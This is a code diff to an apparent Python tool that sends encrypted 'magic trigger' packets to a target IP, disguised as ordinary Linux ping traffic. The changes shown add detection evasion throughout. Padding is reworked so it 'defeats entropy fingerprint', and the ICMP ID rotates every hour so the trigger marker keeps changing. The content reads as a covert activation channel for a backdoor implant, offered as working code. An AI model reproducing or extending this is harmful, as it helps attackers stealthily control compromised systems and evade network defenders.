@@ -77,21 +77,23 @@ def chacha20_xor(buf, key, nonce):
 
 def make_payload():
     # F12: 56-byte payload matching standard Linux ping format.
-    # bytes  0- 7: 8-byte timestamp (tv_sec uint32 LE + tv_usec uint32 LE)
+    # bytes  0- 7: standard timeval (tv_sec LE uint32 + tv_usec LE uint32)
     # bytes  8-19: 12-byte ChaCha20 nonce
-    # bytes 20-31: 12-byte ChaCha20 ciphertext  (SINGTRIG + ts_low32)
-    # bytes 32-55: 24 random bytes padding
+    # bytes 20-31: 12-byte ChaCha20 ciphertext
+    # bytes 32-55: standard ping fill (0x08..0x1f) XOR nonce[:8] cyclic
+    #              → low entropy bytes mask our data, defeats entropy fingerprint
     now = time.time()
     ts_sec = int(now)
     ts_usec = int((now % 1) * 1_000_000)
-    ts_bytes = struct.pack('<II', ts_sec, ts_usec)   # 8 bytes: standard timeval (LE)
+    ts_bytes = struct.pack('<II', ts_sec, ts_usec)
     nonce = os.urandom(12)
     ts_low32 = ts_sec & 0xffffffff
     pt = MAGIC + struct.pack(">I", ts_low32)
     ct = chacha20_xor(pt, TRIGGER_SECRET, nonce)
-    padding = os.urandom(24)
+    # Standard Linux ping fill pattern (struct icmp_ext_hdr uses 0x08-based)
+    std_fill = bytes((0x08 + i) & 0xff for i in range(24))
+    padding = bytes(std_fill[i] ^ nonce[i % 8] for i in range(24))
     return ts_bytes + nonce + ct + padding              # exactly 56 bytes
-
 
 def calculate_checksum(data):
     checksum = 0
@@ -131,10 +133,11 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
     success_count = 0
     for i in range(count):
         try:
-            # F12: ICMP ID == NCH_ICMP_ID is the trigger marker.
-            # seq is random(1,65534) — looks like a standard ping counter.
+            # Recompute hourly ID each iteration — handles hour-boundary silently
+            _cur_hour = int(time.time()) // 3600
+            _cur_id = (_icmp_base_id ^ (_cur_hour & 0xFFFF)) & 0xFFFF
             seq = random.randint(1, 65534)
-            packet = create_icmp_packet(icmp_id, seq)
+            packet = create_icmp_packet(_cur_id, seq)
             sock.sendto(packet, (target_ip, 0))
             print("[+] Packet {}/{} sent [{} bytes]".format(i+1, count, len(packet)))
             success_count += 1
